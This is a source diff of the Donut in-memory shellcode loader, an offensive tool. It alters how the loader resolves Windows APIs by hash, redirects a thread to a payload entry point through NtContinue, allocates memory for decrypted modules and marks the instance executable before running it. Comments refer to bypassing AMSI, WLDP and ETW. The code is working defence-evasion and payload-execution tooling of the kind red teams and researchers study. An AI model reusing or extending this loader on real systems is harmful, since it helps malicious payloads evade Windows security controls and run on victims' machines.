@@ -41,6 +41,7 @@ HANDLE DonutLoader(PDONUT_INSTANCE inst) {
     ULONG64            hash;
     HANDLE             h = NULL;
     CONTEXT            c;
+    LPVOID             host;
     
     DPRINT("sizeof(DONUT_INSTANCE)        : %zu\n", sizeof(DONUT_INSTANCE));
     DPRINT("offsetof(DONUT_INSTANCE, api) : %zu\n", offsetof(DONUT_INSTANCE, api));
@@ -60,19 +61,30 @@ HANDLE DonutLoader(PDONUT_INSTANCE inst) {
         DPRINT("FAILED");
         return (HANDLE)-1;
       }
+      
+      DPRINT("Resolving address of NtContinue");
+      hash = inst->api.hash[ (offsetof(DONUT_INSTANCE, api.NtContinue) - offsetof(DONUT_INSTANCE, api)) / sizeof(ULONG_PTR)];
+      _NtContinue = (NtContinue_t)xGetProcAddressByHash(inst, hash, inst->iv);
+      
+      DPRINT("Resolving address of GetThreadContext");
+      hash = inst->api.hash[ (offsetof(DONUT_INSTANCE, api.GetThreadContext) - offsetof(DONUT_INSTANCE, api)) / sizeof(ULONG_PTR)];
+      _GetThreadContext = (GetThreadContext_t)xGetProcAddressByHash(inst, hash, inst->iv);
 
       DPRINT("Resolving address of GetCurrentThread");
       hash = inst->api.hash[ (offsetof(DONUT_INSTANCE, api.GetCurrentThread) - offsetof(DONUT_INSTANCE, api)) / sizeof(ULONG_PTR)];
       _GetCurrentThread = (GetCurrentThread_t)xGetProcAddressByHash(inst, hash, inst->iv);
+
+      // get the base address of the host process's executable
+      host = inst->api.GetModuleHandle(NULL);
       
       if(_NtContinue != NULL && _GetThreadContext != NULL && _GetCurrentThread != NULL) {
         c.ContextFlags = CONTEXT_FULL;
         _GetThreadContext(_GetCurrentThread(), &c);
         #ifdef _WIN64
-          c.Rip = inst->oep;
+          c.Rip = RVA2VA(DWORD64, host, inst->oep);
           c.Rsp &= -16;
         #else
-          c.Eip = inst->oep;
+          c.Eip = RVA2VA(DWORD64, host, inst->oep);
           c.Esp &= -4;
         #endif
         DPRINT("Calling NtContinue");
@@ -100,9 +112,6 @@ DWORD MainProc(PDONUT_INSTANCE inst) {
     NTSTATUS             nts;
     PCHAR                str;
     CHAR                 path[MAX_PATH];
-    NTSTATUS             status;
-    SIZE_T               rs;
-    PSYSCALL_LIST        syscall_list;
     
     DPRINT("Maru IV : %" PRIX64, inst->iv);
     
@@ -155,7 +164,7 @@ DWORD MainProc(PDONUT_INSTANCE inst) {
       // load pointer to data just past len + key
       inst_data = (PBYTE)inst + offsetof(DONUT_INSTANCE, api_cnt);
       
-      DPRINT("Decrypting %li bytes of instance", inst->len - offsetof(DONUT_INSTANCE, api_cnt));
+      DPRINT("Decrypting %li bytes of instance", inst->len);
       
       donut_decrypt(inst->key.mk, 
               inst->key.ctr, 
@@ -229,20 +238,8 @@ DWORD MainProc(PDONUT_INSTANCE inst) {
       DPRINT("Module is embedded.");
       mod = (PDONUT_MODULE)&inst->module.x;
     }
-
-    DPRINT("Allocating the syscall table");
-    syscall_list = _VirtualAlloc(NULL, sizeof(SYSCALL_LIST), MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-    inst->syscall_list = (ULONG_PTR)syscall_list;
-    if (syscall_list == NULL) {
-      // terminate host process?
-      if(inst->exit_opt == DONUT_OPT_EXIT_PROCESS) {
-        DPRINT("Terminating host process");
-        _RtlExitUserProcess(0);
-      }
-      return -1;
-    }
     
-    // try bypassing AMSI and WLDP?
+    // try bypassing AMSI, WLDP, and ETW?
     if(inst->bypass != DONUT_BYPASS_NONE) {
       // Try to disable AMSI
       disabled = DisableAMSI(inst);
@@ -271,11 +268,11 @@ DWORD MainProc(PDONUT_INSTANCE inst) {
         mod->len + sizeof(DONUT_MODULE));
       
       // allocate memory for module information + size of decompressed data
-      unpck = NULL;
-      rs = ((sizeof(DONUT_MODULE) + mod->len) + 4095) & -4096;
-      status = NtAllocateVirtualMemory(NtCurrentProcess(), (PVOID)&unpck, 0, &rs, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE, syscall_list);
+      unpck = (PDONUT_MODULE)_VirtualAlloc(
+        NULL, ((sizeof(DONUT_MODULE) + mod->len) + 4095) & -4096, 
+        MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
         
-      if(!NT_SUCCESS(status)) goto erase_memory;
+      if(unpck == NULL) goto erase_memory;
       
       // copy the existing information to new block
       DPRINT("Duplicating DONUT_MODULE");
@@ -333,6 +330,14 @@ DWORD MainProc(PDONUT_INSTANCE inst) {
     {
       RunScript(inst, mod);
     }
+
+    // if user specified to block instead of exit, then block infinitely before cleanup
+    if (inst->exit_opt == DONUT_OPT_EXIT_BLOCK) {
+      DPRINT("Execution complete. Blocking indefintely.");
+      for (int x = 0; ; x--) {
+        x += 1;
+      }
+    }
     
 erase_memory:
     // if module was downloaded
@@ -344,8 +349,7 @@ erase_memory:
         Memset(inst->module.p, 0, (DWORD)inst->mod_len);
         
         // free memory
-        rs = 0;
-        NtFreeVirtualMemory(NtCurrentProcess(), (PVOID)&inst->module.p, &rs, MEM_RELEASE, syscall_list);
+        _VirtualFree(inst->module.p, 0, MEM_RELEASE | MEM_DECOMMIT);
         inst->module.p = NULL;
       }
     }
@@ -357,7 +361,6 @@ erase_memory:
     Memset(inst, 0, inst->len);
     
     DPRINT("Releasing RW memory for instance");
-    _VirtualFree((PVOID)(ULONG_PTR)inst->syscall_list, 0, MEM_DECOMMIT | MEM_RELEASE);
     _VirtualFree(inst, 0, MEM_DECOMMIT | MEM_RELEASE);
     
     if(term) {
@@ -382,7 +385,7 @@ int ansi2unicode(PDONUT_INSTANCE inst, CHAR input[], WCHAR output[DONUT_MAX_NAME
 #include "inmem_pe.c"        // Unmanaged PE/DLL files
 #include "inmem_script.c"    // VBS/JS files
 
-#include "bypass.c"          // Bypass AMSI and WLDP
+#include "bypass.c"          // Bypass AMSI,WLDP, and ETW
 #include "getpc.c"           // code stub to return program counter (always at the end!)
 
 // the following code is *only* for development purposes
@@ -430,18 +433,20 @@ int main(int argc, char *argv[]) {
     
     if(inst != NULL) {
       fread(inst, 1, fs.st_size, fd);
-
-      printf("Running...");
-    
-      // run payload with instance
-      h = DonutLoader(inst);
       
-      if(h != (HANDLE)-1 && inst->oep != 0) {
-        printf("\nWaiting...");
-        WaitForSingleObject(h, INFINITE);
+      // change protection to PAGE_EXECUTE_READ
+      if(VirtualProtect((LPVOID)inst, fs.st_size, PAGE_EXECUTE_READ, &old)) {
+        printf("Running...");
+      
+        // run payload with instance
+        h = DonutLoader(inst);
+        
+        if(h != (HANDLE)-1 && inst->oep != 0) {
+          printf("\nWaiting...");
+          WaitForSingleObject(h, INFINITE);
+        }
       }
       // deallocate
-      VirtualFree((LPVOID)(ULONG_PTR)inst->syscall_list, 0, MEM_DECOMMIT | MEM_RELEASE);
       VirtualFree((LPVOID)inst, 0, MEM_DECOMMIT | MEM_RELEASE);
     }
     fclose(fd);
